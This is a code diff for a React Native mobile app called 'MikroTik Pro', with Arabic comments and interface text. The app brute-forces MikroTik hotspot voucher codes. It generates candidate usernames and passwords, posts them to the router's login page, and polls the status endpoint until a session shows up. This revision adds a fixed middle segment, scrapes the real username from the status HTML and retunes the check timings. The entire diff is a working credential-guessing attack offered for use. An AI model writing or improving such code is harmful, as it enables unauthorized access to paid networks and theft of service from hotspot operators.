@@ -4,7 +4,7 @@ import { WebView } from 'react-native-webview';
 
 const STATUS_PATH = "/status?var=callBack";
 const FRESH_UPTIME_SECONDS = 15;
-const USER_AGENT = "Mozilla/5.0 (Linux; Android 10; SM-G973F) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36";
+const USER_AGENT = "Mozilla/5.0 (Linux; Android 13; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36";
 
 const CustomSlider = ({ value, min, max, step, onChange, display }) => (
   <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 10 }}>
@@ -26,11 +26,11 @@ export default function App() {
   const [charSet, setCharSet] = useState('1');
   const [length, setLength] = useState('4');
   const [prefix, setPrefix] = useState('');
+  const [middle, setMiddle] = useState(''); // 🌟 جديد من كود Nexora
   const [suffix, setSuffix] = useState('');
   const [allowedDigits, setAllowedDigits] = useState('');
   
   const [attempts, setAttempts] = useState('100');
-  const [parallel, setParallel] = useState(5);
   const [waitDelay, setWaitDelay] = useState(0.5);
   const [isRelaxMode, setIsRelaxMode] = useState(false);
   
@@ -72,20 +72,26 @@ export default function App() {
     }
   };
 
+  // 🌟 دالة توليد الكرت مطابقة لـ Nexora (تقسيم الأرقام)
   const generateVoucher = () => {
     for (let a = 0; a < 100; a++) {
-      const uLen = (parseInt(length) || 4) - (prefix.length + suffix.length);
+      const uLen = (parseInt(length) || 4) - (prefix.length + middle.length + suffix.length);
       const uChars = getChars(charSet, allowedDigits);
       const userBody = generateString(uChars, uLen > 0 ? uLen : 1);
-      const username = prefix + userBody + suffix;
+      
+      const half1 = Math.floor(userBody.length / 2);
+      const part1 = userBody.substring(0, half1);
+      const part2 = userBody.substring(half1);
+      
+      const username = prefix + part1 + middle + part2 + suffix;
+      
       let password = "";
       if (networkType === '2') password = username;
       else if (networkType === '3') {
-        const pLen = (parseInt(length) || 4) - (prefix.length + suffix.length);
-        const pChars = getChars(charSet, '');
-        const passBody = generateString(pChars, pLen > 0 ? pLen : 1);
-        password = prefix + passBody + suffix;
+        const pLen = (parseInt(length) || 4) - (prefix.length + middle.length + suffix.length);
+        password = generateString(getChars(charSet, ''), pLen);
       }
+      
       const key = `${username}|${password}`;
       if (!historyRef.current.has(key)) {
         historyRef.current.add(key);
@@ -95,18 +101,27 @@ export default function App() {
     return null;
   };
 
-  const isLoggedIn = (st) => {
-    if (!st) return false;
-    const val = st.logged_in;
-    return val === true || val === 'true' || val === '1' || val === 'yes' || val === 'on';
-  };
-
   const parseUptime = (s) => {
     if (!s) return -1;
     const cleanStr = String(s).replace(/\s+/g, '');
     const m = cleanStr.match(/^(?:(\d+)d)?(?:(\d+)h)?(?:(\d+)m)?(?:(\d+)s)?$/);
     if (!m) return -1;
     return (parseInt(m[1]||0) * 86400) + (parseInt(m[2]||0) * 3600) + (parseInt(m[3]||0) * 60) + parseInt(m[4]||0);
+  };
+
+  // 🌟 فحص الحالة مطابق لـ Nexora
+  const statusActive = (st) => {
+    if (!st) return false;
+    const li = String(st.logged_in || '').toLowerCase();
+    if (!(li === 'yes' || li === 'true' || li === '1' || li === 'on')) return false;
+    
+    const ip = String(st.ip || '').trim();
+    const uptime = String(st.uptime || '').trim();
+    const user = String(st.username || '').trim();
+    
+    if (user && user !== '-' && user !== 'N/A') return true;
+    if (ip && ip !== '-' && uptime && uptime !== '-') return true;
+    return false;
   };
 
   const getStatus = async (baseUrl, cookieStr) => {
@@ -124,17 +139,32 @@ export default function App() {
     } catch { return null; }
   };
 
-  // 🌟 المحرك المحدث (يدعم الكوكيز يدوياً ويجرب POST و GET)
+  // 🌟 قراءة الاسم الحقيقي من HTML (مطابقة لـ Nexora)
+  const readRealUsername = async (baseUrl, cookieStr) => {
+    try {
+      const res = await fetch(baseUrl + '/status', { headers: { 'User-Agent': USER_AGENT, 'Cookie': cookieStr } });
+      const html = await res.text();
+      const m1 = html.match(/"username"\s*:\s*"([^"]+)"/);
+      if (m1) return m1[1];
+      const m2 = html.match(/name=["']username["'][^>]*value=["']([^"']+)["']/);
+      if (m2) return m2[1];
+      const m3 = html.match(/<td[^>]*>\s*[Uu]sername\s*<\/td>\s*<td[^>]*>\s*([^<\s]+)/);
+      if (m3) return m3[1];
+      return null;
+    } catch { return null; }
+  };
+
+  // 🌟 المحرك المحدث ليطابق Nexora تماماً
   const checkVoucher = async (voucher, baseUrl) => {
     const { username, password } = voucher;
-    const before = await getStatus(baseUrl);
-    const beforeActive = isLoggedIn(before);
-    const beforeUptime = before ? parseUptime(before.uptime) : -1;
+    let sessionCookie = `username=${username}; password=${password || ''}`;
 
-    let sessionCookie = `username=${username}; password=${password}`;
+    const before = await getStatus(baseUrl, sessionCookie);
+    const beforeUptime = before ? parseUptime(before.uptime) : -1;
+    const beforeActive = statusActive(before);
 
     try {
-      const res = await fetch(baseUrl + '/login', {
+      await fetch(baseUrl + '/login', {
         method: 'POST',
         headers: { 
           'Content-Type': 'application/x-www-form-urlencoded',
@@ -142,46 +172,39 @@ export default function App() {
           'Cookie': sessionCookie,
           'Referer': baseUrl + '/login'
         },
-        body: `username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}&popup=true`
+        body: `username=${encodeURIComponent(username)}&password=${encodeURIComponent(password || '')}&dst=${encodeURIComponent(baseUrl + '/')}&popup=true`
       });
-      const setCookie = res.headers.get('set-cookie');
-      if (setCookie) sessionCookie += '; ' + setCookie;
     } catch (e) {}
 
-    const checks = [0, 150, 400];
+    // 🌟 فترات الفحص الثمانية من كود Nexora
+    const checks = [150, 200, 250, 300, 400, 500, 700, 900];
     for (let i = 0; i < checks.length; i++) {
-      if (i > 0) await new Promise(r => setTimeout(r, checks[i] - checks[i-1]));
-      const st = await getStatus(baseUrl, sessionCookie);
-      if (!st) continue;
+      await new Promise(r => setTimeout(r, checks[i]));
       
-      const u = String(st.username || '').trim();
-      const nowActive = isLoggedIn(st);
-      const nowUptime = parseUptime(st.uptime);
+      const afterJson = await getStatus(baseUrl, sessionCookie);
+      if (!afterJson) continue;
       
-      if (u && u === username) return { success: true, status: st };
-      if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
-      if (nowActive && !beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
+      let user = String(afterJson.username || '').trim();
+      const nowUptime = parseUptime(afterJson.uptime);
+      const nowActive = statusActive(afterJson);
+      
+      let signal = false;
+      if (user && user !== '-' && user === username) signal = true;
+      if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) signal = true;
+      if (nowActive && !beforeActive) signal = true;
+      
+      if (!signal) continue;
+      
+      const realUser = await readRealUsername(baseUrl, sessionCookie);
+      if (realUser && realUser !== '-' && realUser !== 'N/A') {
+        user = realUser;
+      } else if (!user || user === '-') {
+        user = username;
+      }
+      
+      return { success: true, status: afterJson, realUser: user };
     }
-
-    try {
-      const getUrl = `${baseUrl}/login?username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}`;
-      await fetch(getUrl, {
-        method: 'GET',
-        headers: { 'User-Agent': USER_AGENT, 'Cookie': sessionCookie, 'Referer': baseUrl + '/login' }
-      });
-    } catch (e) {}
-
-    await new Promise(r => setTimeout(r, 400));
-    const st = await getStatus(baseUrl, sessionCookie);
-    if (st) {
-      const u = String(st.username || '').trim();
-      const nowActive = isLoggedIn(st);
-      const nowUptime = parseUptime(st.uptime);
-      if (u && u === username) return { success: true, status: st };
-      if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
-      if (nowActive && !beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
-    }
-
+    
     return { success: false, status: null };
   };
 
@@ -221,7 +244,6 @@ export default function App() {
     }
   };
 
-  // 🌟 أداة اختبار كرت واحد
   const testSingleCard = async () => {
     if (!testCard) return setLogs("⚠️ يرجى كتابة كرت صحيح للتجربة أولاً.");
     setLogs(`⏳ جاري تجربة الكرت: ${testCard}...`);
@@ -231,7 +253,7 @@ export default function App() {
     
     const res = await checkVoucher({ username: testCard, password: '' }, baseUrl);
     if (res.success) {
-      setLogs(`✅ الكرت (${testCard}) صحيح 100%!\nالبيانات: ${JSON.stringify(res.status)}`);
+      setLogs(`✅ الكرت (${res.realUser}) صحيح 100%!\nالبيانات: ${JSON.stringify(res.status)}`);
     } else {
       setLogs(`❌ الكرت (${testCard}) فشل. الراوتر لم يتعرف عليه.`);
     }
@@ -255,10 +277,9 @@ export default function App() {
     baseUrl = baseUrl.split('/login')[0];
     
     const count = parseInt(attempts) || 100;
-    const par = parseInt(parallel) || 5;
     const delayMs = (parseFloat(waitDelay) || 0.5) * 1000;
     
-    setLogs(`بدء المحرك...\nعمال: ${par}\nانتظار: ${waitDelay}s`);
+    setLogs(`بدء المحرك...\nانتظار: ${waitDelay}s`);
 
     const worker = async () => {
       while (!stopRef.current) {
@@ -275,21 +296,20 @@ export default function App() {
         const res = await checkVoucher(v, baseUrl);
         
         if (res.success) {
-          setFoundCards(prev => [...prev, v.username]);
-          setLogs(prev => `🎉 الكرت الصحيح: ${v.username}\n` + prev);
+          setFoundCards(prev => [...prev, res.realUser]);
+          setLogs(prev => `🎉 الكرت الصحيح: ${res.realUser}\n` + prev);
           Vibration.vibrate(1000);
-          Alert.alert("🎉 كرت صحيح!", `الكرت: ${v.username}`);
+          Alert.alert("🎉 كرت صحيح!", `الكرت: ${res.realUser}`);
           stopRef.current = true;
           break;
         }
+        
         if (isRelaxMode && n % 50 === 0) await new Promise(r => setTimeout(r, 3000));
-        await new Promise(r => setTimeout(r, delayMs));
+        await new Promise(r => setTimeout(r, delayMs + 50));
       }
     };
     
-    const workers = [];
-    for (let i = 0; i < par; i++) workers.push(worker());
-    await Promise.all(workers);
+    await worker();
     
     setIsRunning(false);
     setLogs(prev => `انتهى. الإجمالي: ${totalAttemptsRef.current}\n` + prev);
@@ -299,7 +319,7 @@ export default function App() {
     <SafeAreaView style={styles.container}>
       <ScrollView contentContainerStyle={styles.scroll}>
         <Text style={styles.headerTitle}>MikroTik Pro</Text>
-        <Text style={styles.headerSub}>النسخة الحقيقية V14</Text>
+        <Text style={styles.headerSub}>النسخة الحقيقية V14 (Nexora Logic)</Text>
 
         <View style={styles.card}>
           <Text style={styles.cardTitle}>① إعدادات الشبكة</Text>
@@ -319,15 +339,14 @@ export default function App() {
             <TouchableOpacity style={[styles.btnSmall, charSet==='3' && styles.btnActive]} onPress={() => setCharSet('3')}><Text style={styles.btnText}>الاثنين</Text></TouchableOpacity>
           </View>
           <TextInput style={styles.input} value={length} onChangeText={setLength} placeholder="الطول" keyboardType="numeric" />
-          <TextInput style={styles.input} value={prefix} onChangeText={setPrefix} placeholder="البداية الثابتة" />
+          <TextInput style={styles.input} value={prefix} placeholder="البداية الثابتة" onChangeText={setPrefix} />
+          <TextInput style={styles.input} value={middle} placeholder="المنتصف الثابت" onChangeText={setMiddle} />
           <TextInput style={styles.input} value={suffix} onChangeText={setSuffix} placeholder="النهاية الثابتة" />
           <TextInput style={styles.input} value={allowedDigits} onChangeText={setAllowedDigits} placeholder="الأرقام المسموحة (مثال: 12345)" />
         </View>
 
         <View style={styles.card}>
           <Text style={styles.cardTitle}>③ الأداء</Text>
-          <Text style={styles.label}>التوازي (1-20)</Text>
-          <CustomSlider value={parallel} min={1} max={20} step={1} onChange={setParallel} display={`${parallel}`} />
           <Text style={styles.label}>الانتظار (0.1-2.0s)</Text>
           <CustomSlider value={waitDelay} min={0.1} max={2.0} step={0.1} onChange={setWaitDelay} display={`${waitDelay.toFixed(1)}s`} />
           <TextInput style={styles.input} value={attempts} onChangeText={setAttempts} placeholder="عدد المحاولات" keyboardType="numeric" />
@@ -364,8 +383,6 @@ export default function App() {
         <TouchableOpacity style={styles.btnDev} onPress={() => setShowDevTools(!showDevTools)}><Text style={styles.btnText}>🛠 أدوات المطور</Text></TouchableOpacity>
         {showDevTools && (
           <View style={styles.cardLog}>
-            <Text style={styles.logText}>المحاولات المخزنة: {historyRef.current.size}</Text>
-            
             <TouchableOpacity style={[styles.btnVerify, {marginTop: 10, marginRight: 0}]} onPress={testConnection}>
               <Text style={styles.btnText}>🔍 فحص استجابة الراوتر (JSON)</Text>
             </TouchableOpacity>
